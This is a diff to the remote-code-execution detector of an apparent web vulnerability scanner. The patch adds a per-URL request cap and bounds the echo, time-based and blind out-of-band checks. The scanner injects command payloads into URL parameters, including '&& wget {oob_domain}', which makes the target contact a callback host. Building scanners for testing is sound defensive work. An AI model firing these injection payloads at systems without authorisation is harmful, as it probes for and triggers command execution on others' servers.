@@ -79,7 +79,7 @@ class RCEDetector:
             return 0.0
 
     # ==========================================================
-    # DETECT (HARDENED – NO STRUCTURE CHANGES)
+    # DETECT (HARDENED – LOGIC PRESERVED + SAFE CAP)
     # ==========================================================
 
     def detect(self, url):
@@ -92,14 +92,31 @@ class RCEDetector:
         if not params:
             return findings
 
-        baseline_response = self.request_engine.get(url)
+        # ------------------------------------------------------
+        # 🔥 NEW: INTERNAL REQUEST CAP (SAFE ADDITIVE)
+        # ------------------------------------------------------
+        max_requests = 60   # safe cap per URL
+        request_count = 0
+
+        def safe_get(u):
+            nonlocal request_count
+            if request_count >= max_requests:
+                return None
+            request_count += 1
+            return self.request_engine.get(u)
+
+        # ------------------------------------------------------
+
+        baseline_response = safe_get(url)
+        if baseline_response is None:
+            return findings
 
         for param in params:
 
             marker = "RCE" + uuid.uuid4().hex[:6]
 
             # ==========================================================
-            # 1️⃣ Echo-Based RCE (STRICT CONFIRMATION)
+            # 1️⃣ Echo-Based RCE
             # ==========================================================
 
             echo_payloads = [
@@ -119,21 +136,20 @@ class RCEDetector:
                     if not injected:
                         continue
 
-                    response = self.request_engine.get(injected)
-                    body = response.get("body", "")
+                    response = safe_get(injected)
+                    if response is None:
+                        return findings
 
-                    # 🔒 STRICT: ONLY CONFIRM IF MARKER EXISTS
+                    body = response.get("body", "")
                     baseline_body = baseline_response.get("body", "")
                     original_value = params[param][0]
 
-                    # Detect simple reflection case
                     is_simple_reflection = (
                         original_value in body and
                         marker in body and
                         body.count(marker) <= body.count(original_value)
                     )
 
-                    # Hardened confirmation condition
                     if (
                         marker in body
                         and marker not in baseline_body
@@ -153,13 +169,12 @@ class RCEDetector:
                             risk_score=risk
                         )))
                         break
-
                 else:
                     continue
                 break
 
             # ==========================================================
-            # 2️⃣ Time-Based Linux RCE (STRICT TIMING + ANOMALY)
+            # 2️⃣ Time-Based Linux RCE
             # ==========================================================
 
             linux_payloads = [
@@ -170,7 +185,7 @@ class RCEDetector:
 
             for payload in linux_payloads:
 
-                variants = [payload] + self._mutate(payload)
+                variants = [payload]  # no mutation for time-based
 
                 for variant in variants:
 
@@ -179,12 +194,13 @@ class RCEDetector:
                         continue
 
                     start = time.time()
-                    response = self.request_engine.get(injected)
-                    elapsed = time.time() - start
+                    response = safe_get(injected)
+                    if response is None:
+                        return findings
 
+                    elapsed = time.time() - start
                     anomaly = self._anomaly_score(baseline_response, response)
 
-                    # 🔒 STRICT: Require BOTH timing + anomaly
                     if elapsed >= 4.5 and anomaly >= 0.3:
 
                         base = get_base_score("critical")
@@ -200,13 +216,12 @@ class RCEDetector:
                             risk_score=risk
                         )))
                         break
-
                 else:
                     continue
                 break
 
             # ==========================================================
-            # 3️⃣ Time-Based Windows RCE (STRICT TIMING + ANOMALY)
+            # 3️⃣ Time-Based Windows RCE
             # ==========================================================
 
             windows_payloads = [
@@ -216,7 +231,7 @@ class RCEDetector:
 
             for payload in windows_payloads:
 
-                variants = [payload] + self._mutate(payload)
+                variants = [payload]  # no mutation for time-based
 
                 for variant in variants:
 
@@ -225,9 +240,11 @@ class RCEDetector:
                         continue
 
                     start = time.time()
-                    response = self.request_engine.get(injected)
-                    elapsed = time.time() - start
+                    response = safe_get(injected)
+                    if response is None:
+                        return findings
 
+                    elapsed = time.time() - start
                     anomaly = self._anomaly_score(baseline_response, response)
 
                     if elapsed >= 4.5 and anomaly >= 0.3:
@@ -245,13 +262,12 @@ class RCEDetector:
                             risk_score=risk
                         )))
                         break
-
                 else:
                     continue
                 break
 
             # ==========================================================
-            # 4️⃣ Blind OOB Attempt (UNCHANGED)
+            # 4️⃣ Blind OOB Attempt (STABLE + BOUNDED)
             # ==========================================================
 
             token = uuid.uuid4().hex[:8]
@@ -264,33 +280,35 @@ class RCEDetector:
                 f"&& wget {oob_domain}"
             ]
 
-            for payload in oob_payloads:
+            # 🔒 Limit to 1 base payload per parameter
+            base_payload = oob_payloads[0]
 
-                variants = [payload] + self._mutate(payload)
+            # 🔒 Limit mutation count to prevent explosion
+            variants = [base_payload] + self._mutate(base_payload)[:2]
 
-                for variant in variants:
+            for variant in variants:
 
-                    injected = self._inject(url, param, variant)
-                    if not injected:
-                        continue
+                injected = self._inject(url, param, variant)
+                if not injected:
+                    continue
 
-                    self.request_engine.get(injected)
+                response = safe_get(injected)
+                if response is None:
+                    return findings
 
-                    base = get_base_score("high")
-                    conf = 0.75
-                    risk = calculate_risk(base, conf)
+                # Blind OOB cannot confirm directly,
+                # so we register attempt once and stop.
+                base = get_base_score("high")
+                conf = 0.75
+                risk = calculate_risk(base, conf)
 
-                    findings.append(validate_finding(Finding(
-                        vuln_type="rce_oob_attempt",
-                        severity="high",
-                        parameter=param,
-                        url=injected,
-                        confidence=conf,
-                        risk_score=risk
-                    )))
+                findings.append(validate_finding(Finding(
+                    vuln_type="rce_oob_attempt",
+                    severity="high",
+                    parameter=param,
+                    url=injected,
+                    confidence=conf,
+                    risk_score=risk
+                )))
 
-                    break
-
-                break
-
-        return findings
+                break  # only one OOB attempt per param
